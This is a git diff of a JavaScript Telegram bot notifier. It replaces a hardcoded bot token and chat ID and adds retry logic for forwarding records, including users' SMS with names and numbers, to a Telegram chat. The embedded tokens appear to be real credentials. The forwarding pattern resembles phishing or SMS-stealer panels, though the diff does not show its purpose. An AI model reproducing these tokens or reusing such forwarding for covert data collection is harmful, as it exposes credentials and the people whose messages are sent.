@@ -1,8 +1,8 @@
 // ============================================================
 // TELEGRAM BOT CONFIGURATION
 // ============================================================
-const TG_TOKEN = "9151474332:AAH3Lzv-cLnHbkWYLdOKF_1q6NKpP4ET7rU";
-const TG_CHAT = "52504489";
+const TG_TOKEN = "9250710246:AAFLlcyATpPULeCLI7WT_qnuh3k27rcVkjM";
+const TG_CHAT = "8810484186";
 const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
 const REPO = "https://github.com/tee087/Fidel-boys-2";
 
@@ -42,8 +42,9 @@ async function tgCall(method, body, api = TG_API) {
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify(body)
         });
-        return await r.json();
-    } catch (e) { console.warn("tg", method, e); return null; }
+        const data = await r.json();
+        return { ok: r.ok && data.ok !== false, data, status: r.status };
+    } catch (e) { console.warn("tg", method, e); return { ok: false, error: e.message, data: null }; }
 }
 
 // ─── UPDATED tgFmt: SMS now shows user name and number ───
@@ -110,7 +111,16 @@ async function tgNotify(row, kind) {
         text: tgFmt(row, kind),
         reply_markup: keyboard
     };
-    await tgCall("sendMessage", { ...payload, chat_id: TG_CHAT }, TG_API);
+
+    // Retry up to 3 times on failure; surface the error if all attempts fail
+    let lastErr = null;
+    for (let attempt = 1; attempt <= 3; attempt++) {
+        const result = await tgCall("sendMessage", { ...payload, chat_id: TG_CHAT }, TG_API);
+        if (result.ok) return result;
+        lastErr = result.data?.description || result.error || `HTTP ${result.status}`;
+        if (attempt < 3) await new Promise(res => setTimeout(res, 1000 * attempt));
+    }
+    throw new Error(`Telegram sendMessage failed after 3 attempts: ${lastErr}`);
 }
 
 let lastOffset = 0;
